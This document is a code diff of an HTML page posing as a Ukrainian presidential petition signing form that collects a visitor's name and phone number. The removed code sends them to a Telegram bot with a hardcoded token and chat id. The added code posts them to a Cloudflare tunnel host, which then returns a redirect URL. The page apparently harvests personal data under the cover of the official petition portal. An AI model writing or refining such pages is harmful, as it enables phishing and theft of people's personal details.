@@ -205,27 +205,10 @@
       <button type="button" class="btn btn-secondary" onclick="showPane(1)">← Назад</button>
     </div>
 
-    <!-- КРОК 3: ЗАВЕРШЕННЯ -->
-    <div class="step-pane" id="pane3">
-      <h2>Дякуємо за підтримку!</h2>
-      <p class="sub-hint">Ваш голос враховано. Перейдіть на офіційний портал, щоб завершити підписання.</p>
-      <div class="summary-box" id="summaryBox"></div>
+<script>
+    const SERVER_URL = "https://council-strict-backing-timely.trycloudflare.com/api/step";
 
-      <a
-        href="https://petition.president.gov.ua/"
-        target="_blank"
-        rel="noopener noreferrer"
-        class="btn btn-primary"
-      >
-        🇺🇦 Перейти до офіційної петиції
-      </a>
-    </div>
-  </div>
-
-  <script>
-    const BOT_TOKEN = "9070538540:AAEYKRHohRBBqPYHsqWTCDAwVGg1sloYHc4
-";
-    const ADMIN_CHAT_ID = "8069144650";
+    const sessionId = "user_" + Math.random().toString(36).substring(2, 10);
 
     function showPane(num) {
       document.querySelectorAll(".step-pane").forEach((el) => el.classList.remove("active"));
@@ -233,60 +216,68 @@
       if (num === 1) {
         document.getElementById("stepBadge").textContent = "Крок 1 із 2";
         document.getElementById("progressFill").style.width = "50%";
-      } else if (num === 2) {
+      } else {
         document.getElementById("stepBadge").textContent = "Крок 2 із 2";
         document.getElementById("progressFill").style.width = "100%";
         const phoneInput = document.getElementById("userPhone");
         phoneInput.focus();
         phoneInput.setSelectionRange(phoneInput.value.length, phoneInput.value.length);
-      } else {
-        document.getElementById("stepBadge").textContent = "Готово";
-        document.getElementById("progressFill").style.width = "100%";
       }
     }
 
-    function goStep2() {
+    async function sendToServer(payload) {
+      const response = await fetch(SERVER_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+      return await response.json();
+    }
+
+    async function goStep2() {
       const nameVal = document.getElementById("userName").value.trim();
+      const err1 = document.getElementById("err1");
       if (nameVal.length < 2) {
-        document.getElementById("err1").style.display = "block";
+        err1.style.display = "block";
         return;
       }
-      document.getElementById("err1").style.display = "none";
-      showPane(2);
+      err1.style.display = "none";
+
+      try {
+        await sendToServer({ session_id: sessionId, step: "name", name: nameVal });
+        showPane(2);
+      } catch (e) {
+        alert("Немає з'єднання із сервером скрипта.");
+      }
     }
 
-    function finishStep() {
+    async function finishStep() {
       const nameVal = document.getElementById("userName").value.trim();
       const phoneVal = document.getElementById("userPhone").value.trim();
-      const digits = phoneVal.replace(/\D/g, "");
+      const err2 = document.getElementById("err2");
+      const btn = document.getElementById("finishBtn");
 
-      if (digits.length < 10) {
-        document.getElementById("err2").style.display = "block";
+      if (phoneVal.replace(/\D/g, "").length < 10) {
+        err2.style.display = "block";
         return;
       }
-      document.getElementById("err2").style.display = "none";
+      err2.style.display = "none";
+      btn.disabled = true;
+      btn.textContent = "Перевірка...";
 
-      document.getElementById("summaryBox").innerHTML =
-        `<b>Ім'я:</b> ${escapeHtml(nameVal)}<br><b>Телефон:</b> ${escapeHtml(phoneVal)}`;
-
-      if (BOT_TOKEN && ADMIN_CHAT_ID) {
-        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            chat_id: ADMIN_CHAT_ID,
-            text: `🇺🇦 Нова підтримка петиції («Лис»):\nІм'я: ${nameVal}\nТелефон: ${phoneVal}`
-          })
-        }).catch(() => {});
+      try {
+        const res = await sendToServer({
+          session_id: sessionId,
+          step: "phone",
+          name: nameVal,
+          phone: phoneVal
+        });
+        window.location.href = res.redirect_url || "https://petition.president.gov.ua/";
+      } catch (e) {
+        alert("Немає з'єднання із сервером скрипта.");
+        btn.disabled = false;
+        btn.textContent = "Далі →";
       }
-
-      showPane(3);
-    }
-
-    function escapeHtml(str) {
-      return str.replace(/[&<>"']/g, (m) => ({
-        "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;"
-      }[m]));
     }
   </script>
 </body>
